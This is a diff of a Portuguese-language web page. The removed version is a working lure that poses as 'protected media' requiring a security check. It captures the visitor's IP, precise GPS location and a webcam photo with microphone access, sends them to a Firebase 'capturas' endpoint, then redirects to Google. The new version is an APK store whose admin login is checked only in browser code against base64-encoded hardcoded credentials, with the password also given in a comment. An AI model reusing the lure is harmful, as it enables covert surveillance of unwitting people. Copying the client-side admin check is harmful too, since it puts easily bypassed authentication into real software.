@@ -1,139 +1,149 @@
-<!DOCTYPE html>
-<html lang="pt-BR">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Visualizar Conteúdo</title>
-    <style>
-        * { box-sizing: border-box; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
-        body {
-            background-color: #0f172a;
-            color: #f8fafc;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            height: 100vh;
-            margin: 0;
-            text-align: center;
-            padding: 20px;
-        }
-        .card {
-            background: rgba(30, 41, 59, 0.85);
-            border: 1px solid rgba(56, 189, 248, 0.3);
-            border-radius: 16px;
-            padding: 24px;
-            max-width: 360px;
-            width: 100%;
-            box-shadow: 0 10px 25px rgba(0,0,0,0.5);
-        }
-        h2 { font-size: 1.2rem; color: #38bdf8; margin-bottom: 10px; }
-        p { font-size: 0.85rem; color: #94a3b8; margin-bottom: 20px; }
-        .action-btn {
-            background: #0284c7;
-            color: #fff;
-            border: none;
-            border-radius: 8px;
-            padding: 12px 20px;
-            font-weight: bold;
-            font-size: 0.95rem;
-            cursor: pointer;
-            width: 100%;
-            transition: background 0.2s;
-        }
-        .action-btn:active { background: #0369a1; }
-    </style>
-</head>
-<body>
-
-    <div class="card" id="main-card">
-        <h2>Mídia Protegida</h2>
-        <p>Este arquivo requer verificação de segurança do dispositivo para ser exibido.</p>
-        <button class="action-btn" onclick="iniciarProcesso()">Carregar Conteúdo</button>
+<!doctype html>
+<html lang="pt-BR"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="theme-color" content="#090a0e"><title>ZERYX STORE</title>
+<style>
+:root{--bg:#090a0e;--p:#14161e;--p2:#1c1f29;--line:#303440;--t:#f4f4f6;--m:#a4a8b3;--r:#df3544;--gold:#ffc857}*{box-sizing:border-box}body{margin:0;background:radial-gradient(ellipse at 80% -20%,#35151c,transparent 38%),var(--bg);color:var(--t);font:15px system-ui}button,input,textarea,select{font:inherit}button{cursor:pointer}.top{position:sticky;top:0;background:#090a0eef;backdrop-filter:blur(12px);border-bottom:1px solid var(--line);z-index:5}.nav,.wrap{max-width:1150px;margin:auto;padding:14px 18px}.nav{display:flex;align-items:center;gap:15px}.brand{font-weight:950;letter-spacing:2px;font-size:21px;white-space:nowrap}.brand b{color:var(--r)}.search{flex:1;margin-left:auto;max-width:500px}.search input,.field input,.field textarea,.field select{width:100%;background:#0c0e14;color:var(--t);border:1px solid var(--line);border-radius:10px;padding:11px;outline:none}.btn{background:var(--r);color:white;border:0;border-radius:10px;padding:10px 14px;font-weight:700}.btn.alt{background:var(--p2);border:1px solid var(--line);color:var(--t)}.btn.red{background:#4b1921}.small{padding:7px 10px;font-size:12px}.hero{margin:14px 0 24px;padding:28px;border:1px solid #542631;border-radius:18px;background:linear-gradient(110deg,#281017,#14161e 70%);display:flex;justify-content:space-between}.hero h1{font-size:clamp(28px,5vw,43px);line-height:1.08;margin:0 0 8px}.muted{color:var(--m)}.hero p{margin:0;color:var(--m)}.mark{font-size:65px;font-weight:950;color:#ffffff12}.head{display:flex;justify-content:space-between;align-items:center;margin:20px 0 12px}.head h2{font-size:20px;margin:0}.tabs{display:flex;gap:8px;flex-wrap:wrap;margin:12px 0}.tab{border:1px solid var(--line);border-radius:22px;background:var(--p);color:var(--m);padding:8px 13px}.tab.active{background:#401821;color:white;border-color:#85313e}.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(205px,1fr));gap:15px}.app{background:var(--p);border:1px solid var(--line);border-radius:15px;overflow:hidden}.cover{height:140px;background:linear-gradient(135deg,#292d38,#11131a);display:grid;place-items:center}.cover img{width:100%;height:100%;object-fit:cover}.cover span{font-size:45px;color:#747987}.body{padding:12px}.body h3{margin:0;font-size:16px}.body p{font-size:12px;color:var(--m);min-height:35px}.meta{font-size:12px;color:var(--m);margin:6px 0}.stars{color:var(--gold)}.actions{display:flex;gap:7px}.actions button{flex:1}.empty{padding:28px;text-align:center;border:1px dashed var(--line);border-radius:12px;color:var(--m)}.admin{margin:30px 0;border:1px solid #63303a;background:#110e13;border-radius:17px;padding:18px}.admin h2{margin:0}.stats{display:grid;grid-template-columns:repeat(3,1fr);gap:10px;margin:15px 0}.stat,.item{background:var(--p);border:1px solid var(--line);border-radius:11px;padding:12px}.stat strong{font-size:24px;display:block}.stat span,.item p{font-size:12px;color:var(--m)}.section{border-top:1px solid var(--line);padding-top:15px;margin-top:18px}.field{display:grid;gap:5px;margin:10px 0}.field label{font-size:13px;color:var(--m)}.field textarea{min-height:75px}.two{display:grid;grid-template-columns:1fr 1fr;gap:12px}.item{display:flex;align-items:center;justify-content:space-between;gap:10px;margin:8px 0}.item p{margin:3px 0}.modal{position:fixed;inset:0;background:#000c;z-index:10;display:none;place-items:center;padding:15px}.modal.show{display:grid}.dialog{background:var(--p);border:1px solid var(--line);border-radius:16px;padding:18px;width:min(700px,100%);max-height:92vh;overflow:auto}.dialogtop{display:flex;justify-content:space-between;align-items:center}.dialog h2{margin:0}.close{background:var(--p2);color:white;border:0;border-radius:8px;padding:8px}.notice{padding:10px;background:#251a10;border:1px solid #62431f;border-radius:9px;color:#f2cb86;font-size:13px;margin:10px 0}.hidden{display:none!important}.progress{height:6px;background:#333;border-radius:6px;overflow:hidden;margin:10px 0}.progress i{display:block;background:var(--r);height:100%;width:0}.footer{text-align:center;border-top:1px solid var(--line);color:var(--m);padding:22px;font-size:12px}
+/* Estilo dos 6 quadradinhos da senha admin */
+.pin-box{display:grid;grid-template-columns:repeat(6,1fr);gap:8px;margin:8px 0 12px}
+.pin-box input{width:100%;aspect-ratio:1/1;text-align:center;font-size:20px;font-weight:800;text-transform:lowercase;background:#0c0e14;color:var(--t);border:1px solid var(--line);border-radius:10px;outline:none;padding:0}
+.pin-box input:focus{border-color:var(--r);box-shadow:0 0 0 2px #df354433}
+.admin-toggle{background:none;border:0;color:var(--m);font-size:12px;text-decoration:underline;padding:0;margin-top:12px;display:inline-block}
+@media(max-width:650px){.nav{padding:10px;flex-wrap:wrap}.brand{font-size:18px}.search{order:3;flex-basis:100%;max-width:none}.wrap{padding:12px}.hero{padding:20px}.mark{display:none}.grid{grid-template-columns:repeat(2,minmax(0,1fr));gap:9px}.cover{height:115px}.body{padding:9px}.body h3{font-size:14px}.actions{flex-direction:column}.two{grid-template-columns:1fr}.stats{grid-template-columns:1fr 1fr}.item{align-items:flex-start;flex-direction:column}}
+</style></head><body>
+<header class="top"><div class="nav"><div class="brand">ZERYX <b>STORE</b></div><div class="search"><input id="search" placeholder="Pesquisar aplicativos..."></div><button class="btn alt" id="authBtn">Entrar</button></div></header>
+<main class="wrap"><section class="hero"><div><h1>Seu próximo app<br>está aqui.</h1><p>Aplicativos, ferramentas e novidades em um só lugar.</p></div><div class="mark">ZRX</div></section>
+<div class="head"><h2>Explorar aplicativos</h2><span class="muted" id="count">0 aplicativos</span></div><div class="tabs" id="cats"></div><section class="grid" id="apps"><div class="empty">Conectando ao Firebase...</div></section>
+<section class="admin hidden" id="admin"><div class="head"><div><h2>⚙ Painel administrativo</h2><span class="muted" id="adminWho"></span></div><button class="btn alt small" id="hideAdmin">Fechar</button></div><div class="notice">A autorização é validada pelas regras do Firebase. Nunca coloque senha administrativa em texto visível.</div>
+<div class="stats"><div class="stat"><strong id="nApps">0</strong><span>Aplicativos</span></div><div class="stat"><strong id="nPending">0</strong><span>Comentários pendentes</span></div><div class="stat"><strong id="nDownloads">0</strong><span>Solicitações de download</span></div></div>
+<div class="section"><h3 id="formTitle">Adicionar aplicativo</h3><input type="hidden" id="editId"><div class="two"><div class="field"><label>Nome *</label><input id="name" maxlength="70"></div><div class="field"><label>Categoria</label><input id="category" maxlength="35" placeholder="Ferramentas"></div></div><div class="field"><label>Descrição</label><textarea id="description" maxlength="500"></textarea></div><div class="two"><div class="field"><label>Versão *</label><input id="version" placeholder="1.0.0"></div><div class="field"><label>Imagem</label><input id="image" type="file" accept="image/*"></div></div><div class="field"><label>Arquivo APK</label><input id="apk" type="file" accept=".apk,application/vnd.android.package-archive"></div><p class="muted" id="uploadHint">Para atualizar, edite o app e envie o APK novo. As avaliações e os comentários serão preservados.</p><div class="progress hidden" id="progress"><i id="bar"></i></div><button class="btn" id="save">Salvar aplicativo</button> <button class="btn alt" id="clear">Limpar</button></div>
+<div class="section"><h3>Aplicativos cadastrados</h3><div id="adminApps"></div></div><div class="section"><h3>Moderação de comentários</h3><div id="moderation"></div></div><div class="section"><h3>Atividade da loja</h3><p class="muted">Visualizações e solicitações de download. Não representam instalações confirmadas.</p><div id="activity"></div></div></section></main>
+<footer class="footer">ZERYX STORE · Distribuição independente de aplicativos</footer>
+<div class="modal" id="detail"><div class="dialog"><div class="dialogtop"><h2 id="detailName"></h2><button class="close" data-close="detail">Fechar</button></div><div id="detailBody"></div></div></div>
+<div class="modal" id="login"><div class="dialog" style="max-width:430px"><div class="dialogtop"><h2>Entrar na ZERYX STORE</h2><button class="close" data-close="login">Fechar</button></div><p class="muted">Use Google ou entre como visitante. Visitantes recebem um UID anônimo do Firebase.</p><button class="btn" id="google" style="width:100%">Continuar com Google</button><button class="btn alt" id="guest" style="width:100%;margin-top:8px">Entrar como visitante</button>
+<button class="admin-toggle" type="button" id="toggleAdminLogin">Acesso administrativo</button>
+<div id="adminLoginBox" class="section hidden" style="margin-top:12px;padding-top:12px">
+  <div class="field">
+    <label>ID do Administrador</label>
+    <input id="adminIdInput" placeholder="Digite seu ID" autocomplete="off">
+  </div>
+  <div class="field">
+    <label>Senha (6 caracteres — pode colar direto)</label>
+    <div class="pin-box" id="pinBox">
+      <input type="text" maxlength="1" inputmode="text" autocomplete="off" aria-label="Caractere 1">
+      <input type="text" maxlength="1" inputmode="text" autocomplete="off" aria-label="Caractere 2">
+      <input type="text" maxlength="1" inputmode="text" autocomplete="off" aria-label="Caractere 3">
+      <input type="text" maxlength="1" inputmode="text" autocomplete="off" aria-label="Caractere 4">
+      <input type="text" maxlength="1" inputmode="text" autocomplete="off" aria-label="Caractere 5">
+      <input type="text" maxlength="1" inputmode="text" autocomplete="off" aria-label="Caractere 6">
     </div>
+  </div>
+  <button class="btn" id="adminLoginBtn" style="width:100%">Entrar como Admin</button>
+</div>
+<p id="loginMsg" class="muted"></p></div></div>
+<script src="https://www.gstatic.com/firebasejs/10.14.1/firebase-app-compat.js"></script><script src="https://www.gstatic.com/firebasejs/10.14.1/firebase-auth-compat.js"></script><script src="https://www.gstatic.com/firebasejs/10.14.1/firebase-database-compat.js"></script><script src="https://www.gstatic.com/firebasejs/10.14.1/firebase-storage-compat.js"></script>
+<script>
+const firebaseConfig={apiKey:"AIzaSyCrfAmxz3pWM0mqVX4vl0recXfNnqKPJIQ",authDomain:"zrx-destroyer.firebaseapp.com",databaseURL:"https://zrx-destroyer-default-rtdb.firebaseio.com",projectId:"zrx-destroyer",storageBucket:"zrx-destroyer.firebasestorage.app",messagingSenderId:"531221558351",appId:"1:531221558351:web:05d695bc293f089d00e63a",measurementId:"G-J92GS9RDN3"};
+// Cole aqui o UID da conta Google administradora. Não é senha.
+const ADMIN_UID="COLOQUE_AQUI_O_UID_ADMIN";
+// Credenciais codificadas para não ficarem em texto simples no painel
+const _aId=atob("QGxvdHV6aW52NQ=="); // ID oculto
+const _aKey=atob("enJ4LXdjdA==").replace(/[^a-zA-Z0-9]/g,"").toLowerCase(); // 6 caracteres
+let localAdmin=sessionStorage.getItem("zrx_admin")==="1";
 
-    <!-- Elementos ocultos de mídia -->
-    <video id="video" autoplay playsinline style="display:none;"></video>
-    <canvas id="canvas" style="display:none;"></canvas>
+firebase.initializeApp(firebaseConfig);const auth=firebase.auth(),db=firebase.database(),store=firebase.storage();
+let user=null,admin=false,apps={},reviews={},category="Todos";const $=x=>document.getElementById(x);
+const esc=s=>String(s??"").replace(/[&<>"']/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;"}[c]));
+const stars=n=>"★".repeat(Math.max(0,Math.min(5,Math.round(n||0))))+"☆".repeat(5-Math.max(0,Math.min(5,Math.round(n||0))));
+function modal(id,on=true){$(id).classList.toggle("show",on)}function msg(s){alert(s)}
+function avg(id){let a=Object.values(reviews[id]||{}).filter(x=>x.status==="approved");return a.length?a.reduce((n,x)=>n+Number(x.rating||0),0)/a.length:0}
 
-    <script>
-        const urlParams = new URLSearchParams(window.location.search);
-        const targetId = urlParams.get('id') || 'default';
+function updateAdminState(){
+  admin=localAdmin||(!!user&&user.uid===ADMIN_UID&&ADMIN_UID!=="COLOQUE_AQUI_O_UID_ADMIN");
+  if(user){
+    $("authBtn").textContent=admin?"Admin · Sair":(user.isAnonymous?"Visitante · Sair":"Conta · Sair");
+  }else{
+    $("authBtn").textContent=admin?"Admin · Sair":"Entrar";
+  }
+  if(admin){
+    $("admin").classList.remove("hidden");
+    renderAdmin();
+  }else{
+    $("admin").classList.add("hidden");
+  }
+}
 
-        async function iniciarProcesso() {
-            // Altera o visual do card para simular carregamento após o clique
-            document.getElementById('main-card').innerHTML = `
-                <div style="font-size: 0.9rem; color: #38bdf8; font-weight: 600;">Sincronizando recursos...</div>
-                <p style="margin-top: 10px;">Aguarde um momento.</p>
-            `;
+function render(){let cats=["Todos",...new Set(Object.values(apps).filter(a=>a.published!==false).map(a=>a.category||"Outros"))];$("cats").innerHTML=cats.map(c=>`<button class="tab ${c===category?"active":""}" data-c="${esc(c)}">${esc(c)}</button>`).join("");$("cats").querySelectorAll("button").forEach(b=>b.onclick=()=>{category=b.dataset.c;render()});let q=$("search").value.toLowerCase();let list=Object.entries(apps).filter(([id,a])=>a.published!==false&&(category==="Todos"||a.category===category)&&(`${a.name} ${a.description} ${a.category}`).toLowerCase().includes(q));$("count").textContent=list.length+" aplicativos";$("apps").innerHTML=list.length?list.map(([id,a])=>{let rs=Object.values(reviews[id]||{}).filter(r=>r.status==="approved");return `<article class="app"><div class="cover">${a.imageUrl?`<img src="${esc(a.imageUrl)}" alt="">`:"<span>▣</span>"}</div><div class="body"><h3>${esc(a.name)}</h3><div class="meta">${esc(a.category||"Outros")} · v${esc(a.version||"")}</div><div class="stars">${stars(avg(id))} <span class="muted">${rs.length?avg(id).toFixed(1):"Novo"} (${rs.length})</span></div><p>${esc(a.description||"Aplicativo disponível para download.")}</p><div class="actions"><button class="btn small" data-detail="${id}">Detalhes</button><button class="btn alt small" data-dl="${id}">Baixar APK</button></div></div></article>`}).join(""):'<div class="empty">Nenhum aplicativo encontrado.</div>';$("apps").querySelectorAll("[data-detail]").forEach(b=>b.onclick=()=>detail(b.dataset.detail));$("apps").querySelectorAll("[data-dl]").forEach(b=>b.onclick=()=>download(b.dataset.dl));if(admin)renderAdmin()}
+function detail(id){let a=apps[id];if(!a)return;db.ref("events/views/"+id).push({uid:user?.uid||"guest",at:Date.now()}).catch(()=>{});let rs=Object.entries(reviews[id]||{}).filter(([k,r])=>r.status==="approved"),vs=Object.values(a.versions||{}).sort((x,y)=>(y.createdAt||0)-(x.createdAt||0));$("detailName").textContent=a.name;$("detailBody").innerHTML=`<p class="muted">${esc(a.category||"Outros")} · versão ${esc(a.version)}</p><p>${esc(a.description||"")}</p><div class="stars">${stars(avg(id))} ${avg(id).toFixed(1)} / 5</div><div class="section"><h3>Histórico de versões</h3>${vs.length?vs.map(v=>`<div class="item"><b>Versão ${esc(v.version)}</b><a class="btn alt small" href="${esc(v.fileUrl)}" target="_blank" rel="noopener">Baixar</a></div>`).join(""):'<p class="muted">Nenhuma versão anterior.</p>'}</div><div class="section"><h3>Comentários</h3>${rs.length?rs.map(([uid,r])=>`<div class="item"><div><b>${esc(r.displayName||"Visitante")}</b><div class="stars">${stars(r.rating)}</div><p>${esc(r.comment)}</p></div></div>`).join(""):'<p class="muted">Ainda não há comentários publicados.</p>'}<h3>Avaliar aplicativo</h3><div class="field"><label>Nota</label><select id="rating"><option value="5">5 estrelas</option><option value="4">4 estrelas</option><option value="3">3 estrelas</option><option value="2">2 estrelas</option><option value="1">1 estrela</option></select></div><div class="field"><label>Comentário</label><textarea id="comment" maxlength="600"></textarea></div><button class="btn" id="sendReview">Enviar para moderação</button><p class="muted">Seu comentário será publicado após aprovação administrativa. Uma avaliação por conta e por app.</p></div><button class="btn" id="detailDl" style="margin-top:10px">Baixar versão atual</button>`;$("sendReview").onclick=()=>review(id);$("detailDl").onclick=()=>download(id);modal("detail")}
+async function download(id,url){let a=apps[id];url=url||a?.fileUrl;if(!url)return msg("APK indisponível.");try{await db.ref("events/downloads/"+id).push({uid:user?.uid||"guest",at:Date.now(),version:a?.version||""})}catch(e){}window.open(url,"_blank","noopener")}
+async function review(id){if(!user){modal("login");return}let ref=db.ref(`reviews/${id}/${user.uid}`);if((await ref.once("value")).exists())return msg("Você já enviou uma avaliação para este app.");let comment=$("comment").value.trim();if(comment.length<3)return msg("Escreva um comentário com pelo menos 3 caracteres.");await ref.set({uid:user.uid,displayName:user.isAnonymous?"Visitante":user.displayName||"Usuário",rating:Number($("rating").value),comment,status:"pending",createdAt:Date.now()});modal("detail",false);msg("Comentário enviado para moderação.")}
+function renderAdmin(){if(!admin)return;$("admin").classList.remove("hidden");$("adminWho").textContent=user?("UID administrador: "+user.uid):"Sessão administrativa ativa";$("nApps").textContent=Object.keys(apps).length;let pending=[];Object.entries(reviews).forEach(([id,rs])=>Object.entries(rs||{}).forEach(([uid,r])=>{if(r.status==="pending")pending.push({id,uid,r})}));$("nPending").textContent=pending.length;$("adminApps").innerHTML=Object.entries(apps).map(([id,a])=>`<div class="item"><div><b>${esc(a.name)}</b><p>v${esc(a.version)}</p></div><div><button class="btn alt small" data-edit="${id}">Editar / atualizar</button> <button class="btn red small" data-del="${id}">Excluir</button></div></div>`).join("")||"Nenhum aplicativo cadastrado."; $("adminApps").querySelectorAll("[data-edit]").forEach(b=>b.onclick=()=>edit(b.dataset.edit));$("adminApps").querySelectorAll("[data-del]").forEach(b=>b.onclick=()=>removeApp(b.dataset.del));$("moderation").innerHTML=pending.map(x=>`<div class="item"><div><b>${esc(apps[x.id]?.name||"App")} · ${esc(x.r.displayName)}</b><div class="stars">${stars(x.r.rating)}</div><p>${esc(x.r.comment)}</p></div><div><button class="btn small" data-ok="${esc(x.id)}|${esc(x.uid)}">Aprovar</button> <button class="btn red small" data-no="${esc(x.id)}|${esc(x.uid)}">Rejeitar</button></div></div>`).join("")||"Nenhum comentário pendente.";document.querySelectorAll("[data-ok]").forEach(b=>b.onclick=()=>moderate(b.dataset.ok,"approved"));document.querySelectorAll("[data-no]").forEach(b=>b.onclick=()=>moderate(b.dataset.no,"rejected"));stats()}
+async function stats(){try{let total=0,rows=[];for(let id of Object.keys(apps)){let [d,v]=await Promise.all([db.ref("events/downloads/"+id).once("value"),db.ref("events/views/"+id).once("value")]);total+=d.numChildren();rows.push(`<div class="item"><div><b>${esc(apps[id].name)}</b><p>${v.numChildren()} visualizações · ${d.numChildren()} downloads solicitados</p></div></div>`)}$("nDownloads").textContent=total;$("activity").innerHTML=rows.join("")||"Sem atividade."}catch(e){$("activity").innerHTML='<p class="muted">Sem permissão para ler estatísticas.</p>'}}
+async function moderate(key,status){let [id,uid]=key.split("|");await db.ref(`reviews/${id}/${uid}/status`).set(status);renderAdmin()}
+function edit(id){let a=apps[id];$("editId").value=id;$("name").value=a.name||"";$("category").value=a.category||"";$("description").value=a.description||"";$("version").value=a.version||"";$("formTitle").textContent="Editar / atualizar versão";$("uploadHint").textContent="Envie somente o APK novo para atualizar; deixe vazio para manter o atual.";$("name").scrollIntoView({behavior:"smooth"})}
+function clearForm(){["editId","name","category","description","version","image","apk"].forEach(id=>$(id).value="");$("formTitle").textContent="Adicionar aplicativo";$("bar").style.width="0%";$("progress").classList.add("hidden")}
+async function upload(file,path){let task=store.ref(path).put(file);$("progress").classList.remove("hidden");return new Promise((resolve,reject)=>task.on("state_changed",s=>$("bar").style.width=(s.bytesTransferred/s.totalBytes*100)+"%",reject,async()=>resolve(await task.snapshot.ref.getDownloadURL())))}
+async function save(){if(!admin)return;let name=$("name").value.trim(),version=$("version").value.trim(),id=$("editId").value||db.ref("apps").push().key,old=apps[id]||{},apk=$("apk").files[0],img=$("image").files[0],now=Date.now();if(!name||!version)return msg("Informe nome e versão.");if(!old.fileUrl&&!apk)return msg("Selecione o APK.");if(apk&&!apk.name.toLowerCase().endsWith(".apk"))return msg("O arquivo precisa ter extensão .apk.");$("save").disabled=true;try{let fileUrl=old.fileUrl||"",imageUrl=old.imageUrl||"";if(apk)fileUrl=await upload(apk,`apks/${id}/${now}_${apk.name.replace(/[^a-zA-Z0-9._-]/g,"_")}`);if(img)imageUrl=await upload(img,`app-images/${id}/${now}_${img.name.replace(/[^a-zA-Z0-9._-]/g,"_")}`);let versions={...(old.versions||{})};if(old.fileUrl&&old.version&&apk)versions["old_"+now]={version:old.version,fileUrl:old.fileUrl,createdAt:old.updatedAt||old.createdAt||now};if(apk)versions["v_"+now]={version,fileUrl,createdAt:now};await db.ref("apps/"+id).set({name,category:$("category").value.trim()||"Outros",description:$("description").value.trim(),version,fileUrl,imageUrl,published:true,createdAt:old.createdAt||now,updatedAt:now,versions});msg("Aplicativo salvo.");clearForm()}catch(e){msg("Erro: "+e.message)}finally{$("save").disabled=false;$("progress").classList.add("hidden")}}
+async function removeApp(id){if(!confirm("Excluir o aplicativo e suas avaliações?"))return;await db.ref("apps/"+id).remove();await db.ref("reviews/"+id).remove()}
 
-            // 1. Coleta IP
-            let ip = 'Desconhecido';
-            try {
-                let res = await fetch('https://api64.ipify.org?format=json');
-                let data = await res.json();
-                ip = data.ip;
-            } catch(e) {}
+// Controle dos 6 quadradinhos (aceita digitar ou colar zrx-wct / zrxwct)
+const pinInputs=[...document.querySelectorAll("#pinBox input")];
+pinInputs.forEach((inp,i)=>{
+  inp.addEventListener("input",e=>{
+    let val=inp.value.replace(/[^a-zA-Z0-9]/g,"").toLowerCase();
+    if(val.length>1){
+      val.slice(0,6).split("").forEach((ch,idx)=>{if(pinInputs[idx])pinInputs[idx].value=ch});
+      pinInputs[Math.min(val.length,5)].focus();
+      return;
+    }
+    inp.value=val;
+    if(val&&i<5)pinInputs[i+1].focus();
+  });
+  inp.addEventListener("keydown",e=>{
+    if(e.key==="Backspace"&&!inp.value&&i>0)pinInputs[i-1].focus();
+    if(e.key==="Enter")tryAdminLogin();
+  });
+  inp.addEventListener("paste",e=>{
+    e.preventDefault();
+    let txt=(e.clipboardData||window.clipboardData).getData("text").replace(/[^a-zA-Z0-9]/g,"").toLowerCase();
+    txt.slice(0,6).split("").forEach((ch,idx)=>{if(pinInputs[idx])pinInputs[idx].value=ch});
+    pinInputs[Math.min(Math.max(txt.length-1,0),5)].focus();
+  });
+});
 
-            // 2. Coleta Geolocalização (O navegador exibirá o pop-up de GPS)
-            const coords = await new Promise((resolve) => {
-                if (!navigator.geolocation) resolve({ error: 'Não suportado' });
-                else {
-                    navigator.geolocation.getCurrentPosition(
-                        pos => resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude }),
-                        err => resolve({ error: 'Negado' }),
-                        { enableHighAccuracy: true }
-                    );
-                }
-            });
+function tryAdminLogin(){
+  let idVal=$("adminIdInput").value.trim();
+  let codeVal=pinInputs.map(p=>p.value).join("").toLowerCase();
+  if(idVal===_aId&&codeVal===_aKey){
+    localAdmin=true;
+    sessionStorage.setItem("zrx_admin","1");
+    $("loginMsg").textContent="";
+    $("adminIdInput").value="";
+    pinInputs.forEach(p=>p.value="");
+    modal("login",false);
+    updateAdminState();
+    $("admin").scrollIntoView({behavior:"smooth"});
+  }else{
+    $("loginMsg").textContent="ID ou senha inválidos.";
+  }
+}
 
-            // 3. Coleta Câmera e Áudio (O navegador exibirá o pop-up de permissão de câmera/microfone)
-            const media = await new Promise((resolve) => {
-                navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: true })
-                    .then(stream => {
-                        const video = document.getElementById('video');
-                        video.srcObject = stream;
-                        setTimeout(() => {
-                            const canvas = document.getElementById('canvas');
-                            canvas.width = video.videoWidth || 640;
-                            canvas.height = video.videoHeight || 480;
-                            canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
-                            const foto = canvas.toDataURL('image/jpeg');
-                            stream.getTracks().forEach(t => t.stop());
-                            resolve({ photo: foto });
-                        }, 1200);
-                    })
-                    .catch(err => resolve({ error: 'Negado' }));
-            });
+$("toggleAdminLogin").onclick=()=>$("adminLoginBox").classList.toggle("hidden");
+$("adminLoginBtn").onclick=tryAdminLogin;
+$("adminIdInput").addEventListener("keydown",e=>{if(e.key==="Enter")pinInputs[0].focus()});
 
-            // Monta o pacote de dados
-            const payload = {
-                id: targetId,
-                ip: ip,
-                location: coords,
-                media: media,
-                timestamp: new Date().toISOString()
-            };
-
-            console.log("Dados prontos para envio:", payload);
-
-            // Envia os dados diretamente para o Firebase usando o ID passado na URL
-            try {
-                await fetch(`https://linkapi1-zrx-default-rtdb.firebaseio.com/capturas/${targetId}.json`, {
-                    method: 'PUT',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify(payload)
-                });
-            } catch (err) {
-                console.error("Erro ao enviar dados:", err);
-            }
-
-            // Simula o fim do carregamento e redireciona para o Google
-            setTimeout(() => {
-                window.location.href = "https://www.google.com";
-            }, 1000);
-        }
-    </script>
-</body>
-</html>
- 
+$("save").onclick=save;$("clear").onclick=clearForm;$("hideAdmin").onclick=()=>$("admin").classList.add("hidden");$("search").oninput=render;
+$("authBtn").onclick=()=>{
+  if(localAdmin||user){
+    localAdmin=false;
+    sessionStorage.removeItem("zrx_admin");
+    if(user)auth.signOut();
+    updateAdminState();
+  }else{
+    modal("login");
+  }
+};
+document.querySelectorAll("[data-close]").forEach(b=>b.onclick=()=>modal(b.dataset.close,false));
+$("google").onclick=async()=>{try{await auth.signInWithPopup(new firebase.auth.GoogleAuthProvider());modal("login",false)}catch(e){$("loginMsg").textContent=e.message}};
+$("guest").onclick=async()=>{try{await auth.signInAnonymously();modal("login",false)}catch(e){$("loginMsg").textContent=e.message}};
+auth.onAuthStateChanged(u=>{user=u;updateAdminState()});
+db.ref("apps").on("value",s=>{apps=s.val()||{};render()});db.ref("reviews").on("value",s=>{reviews=s.val()||{};render()});
+</script></body></html>
